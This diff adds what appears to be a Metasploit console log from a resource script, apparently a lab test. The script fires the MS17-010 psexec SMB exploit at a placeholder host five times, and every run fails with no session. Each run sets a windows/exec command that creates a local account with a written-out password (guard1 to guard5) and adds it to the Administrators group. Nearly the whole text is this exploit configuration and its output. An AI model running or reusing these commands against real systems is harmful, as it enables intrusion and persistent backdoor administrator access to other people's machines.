@@ -1,0 +1,72 @@
+[*] Processing /msf/guard_test5.rc for ERB directives.
+resource (/msf/guard_test5.rc)> use exploit/windows/smb/ms17_010_psexec
+[*] No payload configured, defaulting to windows/meterpreter/reverse_tcp
+resource (/msf/guard_test5.rc)> set RHOSTS TARGET
+RHOSTS => TARGET
+resource (/msf/guard_test5.rc)> set TARGET 2
+TARGET => 2
+resource (/msf/guard_test5.rc)> set PAYLOAD windows/exec
+PAYLOAD => windows/exec
+resource (/msf/guard_test5.rc)> set WfsDelay 10
+WfsDelay => 10
+resource (/msf/guard_test5.rc)> set CMD cmd.exe /c net user guard1 GuardTest1!Lab /add & net localgroup administrators guard1 /add
+CMD => cmd.exe /c net user guard1 GuardTest1!Lab /add & net localgroup administrators guard1 /add
+resource (/msf/guard_test5.rc)> run
+[*] TARGET:445 - Target OS: Windows 5.0
+[*] TARGET:445 - Filling barrel with fish... done
+[*] TARGET:445 - <---------------- | Entering Danger Zone | ---------------->
+[*] TARGET:445 - 	[*] Preparing dynamite...
+[*] TARGET:445 - 		Trying stick 1 (x86)...Miss
+[*] TARGET:445 - <---------------- | Leaving Danger Zone | ---------------->
+[-] TARGET:445 - Unable to control groom transaction
+[*] Exploit completed, but no session was created.
+resource (/msf/guard_test5.rc)> sleep 25
+resource (/msf/guard_test5.rc)> set CMD cmd.exe /c net user guard2 GuardTest2!Lab /add & net localgroup administrators guard2 /add
+CMD => cmd.exe /c net user guard2 GuardTest2!Lab /add & net localgroup administrators guard2 /add
+resource (/msf/guard_test5.rc)> run
+[*] TARGET:445 - Target OS: Windows 5.0
+[*] TARGET:445 - Filling barrel with fish... done
+[*] TARGET:445 - <---------------- | Entering Danger Zone | ---------------->
+[*] TARGET:445 - 	[*] Preparing dynamite...
+[*] TARGET:445 - 		Trying stick 1 (x86)...Miss
+[*] TARGET:445 - <---------------- | Leaving Danger Zone | ---------------->
+[-] TARGET:445 - Unable to control groom transaction
+[*] Exploit completed, but no session was created.
+resource (/msf/guard_test5.rc)> sleep 25
+resource (/msf/guard_test5.rc)> set CMD cmd.exe /c net user guard3 GuardTest3!Lab /add & net localgroup administrators guard3 /add
+CMD => cmd.exe /c net user guard3 GuardTest3!Lab /add & net localgroup administrators guard3 /add
+resource (/msf/guard_test5.rc)> run
+[*] TARGET:445 - Target OS: Windows 5.0
+[*] TARGET:445 - Filling barrel with fish... done
+[*] TARGET:445 - <---------------- | Entering Danger Zone | ---------------->
+[*] TARGET:445 - 	[*] Preparing dynamite...
+[*] TARGET:445 - 		Trying stick 1 (x86)...Miss
+[*] TARGET:445 - <---------------- | Leaving Danger Zone | ---------------->
+[-] TARGET:445 - Unable to control groom transaction
+[*] Exploit completed, but no session was created.
+resource (/msf/guard_test5.rc)> sleep 25
+resource (/msf/guard_test5.rc)> set CMD cmd.exe /c net user guard4 GuardTest4!Lab /add & net localgroup administrators guard4 /add
+CMD => cmd.exe /c net user guard4 GuardTest4!Lab /add & net localgroup administrators guard4 /add
+resource (/msf/guard_test5.rc)> run
+[*] TARGET:445 - Target OS: Windows 5.0
+[*] TARGET:445 - Filling barrel with fish... done
+[*] TARGET:445 - <---------------- | Entering Danger Zone | ---------------->
+[*] TARGET:445 - 	[*] Preparing dynamite...
+[*] TARGET:445 - 		Trying stick 1 (x86)...Miss
+[*] TARGET:445 - <---------------- | Leaving Danger Zone | ---------------->
+[-] TARGET:445 - Unable to control groom transaction
+[*] Exploit completed, but no session was created.
+resource (/msf/guard_test5.rc)> sleep 25
+resource (/msf/guard_test5.rc)> set CMD cmd.exe /c net user guard5 GuardTest5!Lab /add & net localgroup administrators guard5 /add
+CMD => cmd.exe /c net user guard5 GuardTest5!Lab /add & net localgroup administrators guard5 /add
+resource (/msf/guard_test5.rc)> run
+[*] TARGET:445 - Target OS: Windows 5.0
+[*] TARGET:445 - Filling barrel with fish... done
+[*] TARGET:445 - <---------------- | Entering Danger Zone | ---------------->
+[*] TARGET:445 - 	[*] Preparing dynamite...
+[*] TARGET:445 - 		Trying stick 1 (x86)...Miss
+[*] TARGET:445 - <---------------- | Leaving Danger Zone | ---------------->
+[-] TARGET:445 - Unable to control groom transaction
+[*] Exploit completed, but no session was created.
+resource (/msf/guard_test5.rc)> sleep 30
+resource (/msf/guard_test5.rc)> exit
